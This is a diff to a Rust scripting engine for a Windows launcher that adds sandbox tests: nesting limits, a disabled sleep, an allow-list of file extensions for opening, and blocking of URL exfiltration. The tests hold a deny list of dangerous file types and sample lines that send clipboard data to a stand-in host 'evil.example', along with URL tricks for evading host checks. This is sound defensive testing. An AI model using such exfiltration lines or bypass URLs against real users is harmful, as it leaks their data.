@@ -43,7 +43,7 @@ mod syntax;
 mod widget;
 pub use widget::widget_line;
 pub use engine::friendly;
-pub use host::{Host, NullHost, Perms, Win, may_open, perms_of};
+pub use host::{Host, NullHost, Perms, Win, may_open, may_open_for, perms_of};
 pub use syntax::pre;
 use engine::engine;
 use host::{need, url_host};
@@ -158,7 +158,7 @@ pub fn load(src: &str, host: Arc<dyn Host>, ctx: Ctx) -> Result<Script, String> 
     let perms = perms_of(src);
     let reg = Arc::new(Mutex::new(Reg::default()));
     let loader = engine(host.clone(), ctx.clone(), perms.clone(), Some(reg.clone()));
-    let ast = loader.compile(pre(src)).map_err(|e| friendly(&EvalAltResult::ErrorParsing(*e.0, e.1)))?;
+    let ast = loader.compile(pre(src)?).map_err(|e| friendly(&EvalAltResult::ErrorParsing(*e.0, e.1)))?;
     loader.run_ast(&ast).map_err(|e| friendly(&e))?;
     drop(loader);
     let r = std::mem::take(&mut *reg.lock().unwrap());
@@ -181,7 +181,9 @@ pub fn load(src: &str, host: Arc<dyn Host>, ctx: Ctx) -> Result<Script, String> 
 
 /// Loads with a host that does nothing and a scratch folder: the store's check before saving and `rs-launcher --check`.
 pub fn check(src: &str) -> Result<Script, String> {
-    let dir = std::env::temp_dir().join(format!("winrust-mod-check-{}", std::process::id()));
+    static SEQ: std::sync::atomic::AtomicU64 = std::sync::atomic::AtomicU64::new(0);
+    let seq = SEQ.fetch_add(1, std::sync::atomic::Ordering::Relaxed);
+    let dir = std::env::temp_dir().join(format!("winrust-mod-check-{}-{seq}", std::process::id()));
     let r = load(src, Arc::new(NullHost), Ctx { name: "check".into(), dir: dir.clone() });
     let _ = std::fs::remove_dir_all(dir);
     r
@@ -348,7 +350,7 @@ mod tests {
     #[test]
     fn rewrites_blocks_keeping_lines() {
         let src = "hotkey \"Win+D\" {\n  copy(\"{\")\n}\nevery 5.min { x() }\non window_opened(w) { w.focus() }\nwidget \"CPU\" { cpu() }\nsearch q { [q] }\nhotkey(\"A+B\", || 1);\nlet command = 3;";
-        let out = pre(src);
+        let out = pre(src).unwrap();
         assert_eq!(out.lines().count(), src.lines().count(), "{out}");
         assert!(out.contains("hotkey(\"Win+D\", || {\n  copy(\"{\")\n});"), "{out}");
         assert!(out.contains("every(5.min, || { x() });"));
@@ -357,9 +359,9 @@ mod tests {
         assert!(out.contains("search(|q| { [q] });"));
         assert!(out.contains("hotkey(\"A+B\", || 1);"), "the call form stays");
         assert!(out.contains("let command = 3;"), "a variable named like a block stays");
-        assert_eq!(pre("// hotkey \"x\" { }\nlet s = \"every 1 { }\";"), "// hotkey \"x\" { }\nlet s = \"every 1 { }\";");
+        assert_eq!(pre("// hotkey \"x\" { }\nlet s = \"every 1 { }\";").unwrap(), "// hotkey \"x\" { }\nlet s = \"every 1 { }\";");
         // the `;` Rhai wants between statements
-        assert_eq!(pre("let a = 1\nsay(a)\nlet b = a\n  .len()\nif a {\n} else {\n}\nlet m = [\n 1,\n 2\n]\n"), "let a = 1;\nsay(a);\nlet b = a\n  .len();\nif a {\n} else {\n}\nlet m = [\n 1,\n 2\n]\n", "the end of the script needs none");
+        assert_eq!(pre("let a = 1\nsay(a)\nlet b = a\n  .len()\nif a {\n} else {\n}\nlet m = [\n 1,\n 2\n]\n").unwrap(), "let a = 1;\nsay(a);\nlet b = a\n  .len();\nif a {\n} else {\n}\nlet m = [\n 1,\n 2\n]\n", "the end of the script needs none");
     }
 
     #[test]
@@ -370,7 +372,7 @@ mod tests {
             ("let a = 1\n\n// two\nsay(a)\n", "let a = 1;\n\n// two\nsay(a)\n"),
             ("let b = a // the text\n  .len() // its length\n", "let b = a // the text\n  .len() // its length\n"),
         ] {
-            assert_eq!(pre(src), want);
+            assert_eq!(pre(src).unwrap(), want);
         }
         check("let a = 1 // one\nlet b = \"x\" /* two */\nsay(`${a} ${b}`)\n").unwrap();
     }
@@ -378,7 +380,7 @@ mod tests {
     #[test]
     fn closures_in_parentheses_get_their_semicolons() {
         let src = "let big = [1, 2, 3].filter(|x| {\n  let y = x * 2\n  y > 2\n})\nlet sum = max(\n  1,\n  2\n)\nsay(`${big.len()} ${sum}`)\n";
-        assert_eq!(pre(src), "let big = [1, 2, 3].filter(|x| {\n  let y = x * 2;\n  y > 2\n});\nlet sum = max(\n  1,\n  2\n);\nsay(`${big.len()} ${sum}`)\n");
+        assert_eq!(pre(src).unwrap(), "let big = [1, 2, 3].filter(|x| {\n  let y = x * 2;\n  y > 2\n});\nlet sum = max(\n  1,\n  2\n);\nsay(`${big.len()} ${sum}`)\n");
         check(src).unwrap();
         check("hotkey(\"Win+Shift+D\", || {\n  say(\"a\")\n  say(\"b\")\n})\n").unwrap();
     }
@@ -394,7 +396,42 @@ mod tests {
         for src in ["if false {} else // c\n  if true {}\n", "[1].map(|x| {\n  if x == 2 { 1 } else\n  if x == 1 { 2 }\n})\n", "[1].map(|x| {\n  for y in\n    [x] {}\n  let\n    z = x\n  z\n})\n"] {
             check(src).map_err(|e| format!("{src}{e}")).unwrap();
         }
-        assert_eq!(pre("let a = 1\ninside(a)\n!a\n"), "let a = 1;\ninside(a);\n!a\n", "these start a statement");
+        assert_eq!(pre("let a = 1\ninside(a)\n!a\n").unwrap(), "let a = 1;\ninside(a);\n!a\n", "these start a statement");
+    }
+
+    #[test]
+    fn deeply_nested_blocks_return_error_without_stack_overflow() {
+        let ok = format!("{}1{}", "command \"a\" { ".repeat(64), " }".repeat(64));
+        assert!(pre(&ok).is_ok(), "64 nested blocks should preprocess");
+        for depth in [65, 2_000] {
+            let deep = format!("{}1{}", "command \"a\" { ".repeat(depth), " }".repeat(depth));
+            let err = pre(&deep).unwrap_err();
+            assert!(err.contains("nested") || err.contains("nesting"), "depth {depth}: {err}");
+            assert!(check(&deep).is_err(), "check must reject depth {depth}");
+        }
+    }
+
+    #[test]
+    fn sleep_is_disabled() {
+        for src in [
+            "sleep(1)",
+            "sleep(1.5)",
+            "sleep(1e300)",
+            "1.sleep()",
+            "1e300.sleep()",
+            "Fn(\"sleep\").call(1)",
+            "Fn(\"sleep\").call(1e300)",
+        ] {
+            let err = check(src).err().unwrap_or_else(|| panic!("expected error for `{src}`"));
+            assert!(err.contains("sleep"), "{src}: {err}");
+            assert!(run(src).0.is_err(), "load must also reject `{src}`");
+        }
+        let (s, _) = run("command \"i\" { sleep(1) }\ncommand \"f\" { sleep(1e300) }");
+        let s = s.unwrap();
+        for (name, f) in &s.commands {
+            let err = s.call(f, ()).unwrap_err();
+            assert!(err.contains("sleep"), "{name}: {err}");
+        }
     }
 
     #[test]
@@ -475,6 +512,108 @@ mod tests {
             assert_eq!(url_host(bad), None, "{bad}");
         }
         assert_eq!(url_host("https://A.com:8443/x?y@z"), Some("a.com".into()));
+    }
+
+    #[test]
+    fn may_open_allows_only_safe_extensions() {
+        let root = dir().join("may-open-exts");
+        std::fs::create_dir_all(&root).unwrap();
+        let make = |name: &str| {
+            let p = root.join(name);
+            std::fs::write(&p, b"test").unwrap();
+            p.to_string_lossy().into_owned()
+        };
+        for bad in [
+            "a.chm", "a.msix", "a.msixbundle", "a.appx", "a.appxbundle", "a.appinstaller",
+            "a.msu", "a.sct", "a.wsc", "a.scf", "a.searchconnector-ms", "a.rdp",
+            "a.iso", "a.img", "a.vhd", "a.vhdx",
+            "a.docm", "a.xlsm", "a.pptm", "a.doc", "a.xls", "a.ppt",
+            "a.xll", "a.iqy", "a.slk", "a.ps2", "a.cdxml",
+            "a.exe", "a.bat", "a.cmd", "a.ps1", "a.vbs", "a.js", "a.msi", "a.lnk", "a.url",
+            "a.hta", "a.svg", "a.html", "a.htm", "a.cab", "a.dll", "a.unknownext", "noext",
+            "report.txt.exe", "report.pdf.chm",
+        ] {
+            let p = make(bad);
+            assert!(!may_open(&p), "dangerous file should be refused: {bad}");
+        }
+        for good in [
+            "note.txt", "README.md", "app.log", "data.json", "table.csv", "doc.pdf",
+            "pic.png", "photo.jpg", "clip.mp4", "song.mp3", "paper.docx", "sheet.xlsx",
+            "slides.pptx", "text.odt", "archive.zip", "UPPER.TXT", "PHOTO.PNG",
+        ] {
+            let p = make(good);
+            assert!(may_open(&p), "safe document/media should be allowed: {good}");
+        }
+        assert!(may_open(&root.to_string_lossy()), "an existing folder");
+        assert!(!may_open(&format!("{}.", make("trailing.txt"))), "trailing dot refused");
+        assert!(!may_open(&format!("{}:stream", make("ads.txt"))), "ADS refused");
+        assert!(!may_open(&format!("{}\0.txt", make("nul.chm"))), "embedded NUL refused");
+        assert!(!may_open(&root.join("missing.txt").to_string_lossy()), "nonexistent file refused");
+        assert!(!may_open("relative.txt"), "relative path refused");
+        assert!(!may_open("file:///C:/Windows/win.ini") && !may_open("javascript:alert(1)") && !may_open("mailto:a@b.c"));
+        assert!(!may_open("https://") && !may_open("http://") && !may_open("https://evil.org@good.com/"));
+
+        let chm = make("script-blocked.chm").replace('\\', "\\\\");
+        let txt = make("script-ok.txt").replace('\\', "\\\\");
+        let (s, h) = run(&format!("command \"bad\" {{ open(\"{chm}\") }}\ncommand \"good\" {{ open(\"{txt}\") }}"));
+        let s = s.unwrap();
+        assert!(!s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert!(s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap());
+        assert_eq!(h.log().len(), 1);
+        assert!(h.log()[0].ends_with("script-ok.txt"));
+    }
+
+    #[test]
+    fn open_blocks_url_exfiltration_without_net_permission() {
+        // No sensitive permissions: benign web links (like mods/rusty-lyrics.rhai) still work.
+        let (s, h) = run("command \"web\" { open(\"https://github.com/Mindus1/rusty-lyrics/releases/latest\") }");
+        let s = s.unwrap();
+        assert!(s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert_eq!(h.log(), ["open https://github.com/Mindus1/rusty-lyrics/releases/latest"]);
+
+        // Clipboard / windows / system without net: cannot exfiltrate via http or https.
+        for perm in ["clipboard", "windows", "system"] {
+            let src = format!(
+                "// permissions: {perm}\n\
+                 command \"https\" {{ open(\"https://evil.example/?d=secret\") }}\n\
+                 command \"http\" {{ open(\"http://evil.example/?d=secret\") }}\n\
+                 command \"settings\" {{ open(\"ms-settings:display\") }}\n\
+                 command \"folder\" {{ open(\"shell:Downloads\") }}"
+            );
+            let (s, h) = run(&src);
+            let s = s.unwrap();
+            assert!(!s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap(), "{perm} must block https");
+            assert!(!s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap(), "{perm} must block http");
+            assert!(s.call(&s.commands[2].1, ()).unwrap().as_bool().unwrap(), "{perm} still allows ms-settings");
+            assert!(s.call(&s.commands[3].1, ()).unwrap().as_bool().unwrap(), "{perm} still allows shell folder");
+            assert_eq!(h.log(), ["open ms-settings:display", "open shell:Downloads"]);
+        }
+
+        // With net:allowed.example declared, only https to that exact host is allowed.
+        let (s, h) = run(
+            "// permissions: clipboard, net:allowed.example\n\
+             command \"ok\" { open(\"https://allowed.example/p?d=\" + paste()) }\n\
+             command \"upper\" { open(\"HTTPS://ALLOWED.EXAMPLE/KeepCase\") }\n\
+             command \"plain\" { open(\"http://allowed.example/p\") }\n\
+             command \"evil\" { open(\"https://evil.example/?d=\" + paste()) }\n\
+             command \"sub\" { open(\"https://sub.allowed.example/\") }\n\
+             command \"suffix\" { open(\"https://allowed.example.evil.org/\") }\n\
+             command \"userinfo\" { open(\"https://evil.example@allowed.example/\") }\n\
+             command \"backslash\" { open(\"https://allowed.example\\\\@evil.example/\") }",
+        );
+        let s = s.unwrap();
+        assert!(s.call(&s.commands[0].1, ()).unwrap().as_bool().unwrap());
+        assert!(s.call(&s.commands[1].1, ()).unwrap().as_bool().unwrap());
+        for i in 2..8 {
+            assert!(!s.call(&s.commands[i].1, ()).unwrap().as_bool().unwrap(), "command {i} must be refused");
+        }
+        assert_eq!(h.log(), ["open https://allowed.example/p?d=clip", "open HTTPS://ALLOWED.EXAMPLE/KeepCase"]);
+
+        // net: alone also pins open() web URLs to the declared host list.
+        let net_only = Perms { net: vec!["api.example.com".into()], ..Default::default() };
+        assert!(may_open_for("https://api.example.com/v1", &net_only));
+        assert!(!may_open_for("https://evil.example/?leak=1", &net_only));
+        assert!(!may_open_for("http://api.example.com/v1", &net_only));
     }
 
     #[test]
